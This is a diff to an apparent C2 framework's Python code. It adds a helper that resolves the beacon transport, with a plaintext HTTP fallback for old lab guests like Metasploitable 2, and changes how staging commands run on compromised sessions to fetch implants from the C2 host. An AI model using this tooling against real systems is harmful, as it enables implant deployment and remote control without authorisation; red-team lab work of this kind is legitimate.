@@ -293,11 +293,7 @@ def beacon_runtime_config(
     cfg = config or BofDeliveryConfig()
     data = payload if payload is not None else load_payload()
     clean_id = sanitize_client_id(client_id)
-    lhost = str(data.get("c2_bind_address", "") or "").strip()
-    if lhost in ("", "0.0.0.0", "::", "*"):
-        lhost = str(data.get("lhost", "127.0.0.1"))
-    c2_port = str(data.get("c2_port", "4444"))
-    url = f"https://{lhost}:{c2_port}"
+    _scheme, c2_port, url = _beacon_transport(data)
     key_path = Path(cfg.sessions_dir) / "key.aes"
     if not key_path.is_file():
         raise ValueError(f"missing C2 AES key at {key_path} (boot the C2 once to generate it)")
@@ -636,6 +632,37 @@ def _raw_stage_for_implant_serving(addon_name: str, binary_path: Path, config: B
             shutil.copy2(config_file, Path(config.sessions_dir) / config_name)
     except OSError as exc:
         log.warning("raw stage copy failed: %s", exc)
+
+
+def _bool_flag(value: Any) -> bool:
+    """Return True for the payload boolean spellings."""
+    if isinstance(value, bool):
+        return value
+    return str(value or "").strip().lower() in ("1", "true", "yes", "on")
+
+
+def _beacon_transport(data: dict[str, Any]) -> tuple[str, str, str]:
+    """Resolve the beacon channel scheme, port and base URL.
+
+    Old guests (Metasploitable 2) cannot negotiate modern TLS, but the C2
+    also exposes the same Flask app on ``http_port``. ``beacon_http_transport``
+    opts a lab into that plaintext bootstrap channel; operator API calls
+    keep using the HTTPS listener.
+
+    Args:
+        data: Live payload mapping.
+
+    Returns:
+        ``(scheme, port, base_url)`` where ``port`` is a string.
+    """
+    host = str(data.get("c2_bind_address", "") or "").strip()
+    if host in ("", "0.0.0.0", "::", "*"):
+        host = str(data.get("lhost", "127.0.0.1") or "127.0.0.1")
+    if _bool_flag(data.get("beacon_http_transport")):
+        port = str(data.get("http_port", "8080") or "8080")
+        return "http", port, f"http://{host}:{port}"
+    port = str(data.get("c2_port", "4444") or "4444")
+    return "https", port, f"https://{host}:{port}"
 
 
 def key_missing_from_error(exc: Exception) -> bool:
@@ -1360,7 +1387,7 @@ def deploy_client(
     payload_lhost = str(data.get("c2_bind_address", "") or "").strip()
     if payload_lhost in ("", "0.0.0.0", "::", "*"):
         payload_lhost = str(data.get("lhost", "127.0.0.1"))
-    c2_port = str(data.get("c2_port", "4444"))
+    stage_scheme, c2_port, _stage_base = _beacon_transport(data)
     hmac_ok = not bool(data.get("c2_require_beacon_hmac", False))
     if not hmac_ok:
         return {
@@ -1420,6 +1447,8 @@ def deploy_client(
             stage_payload_b64=stage_payload_b64 or "",
             stage_token=str(data.get("stage_token", "") or ""),
         )
+        if stage_scheme == "http":
+            remote_line = remote_line.replace("https://", "http://")
         session.run(remote_line, timeout=60)
         style = "disk" if "curl" in template else ("upstream-stage" if "stage_payload_b64" in template else "raw-s")
         attempts.append({"attempt": index, "style": style, "ran": True, "waited": probe})
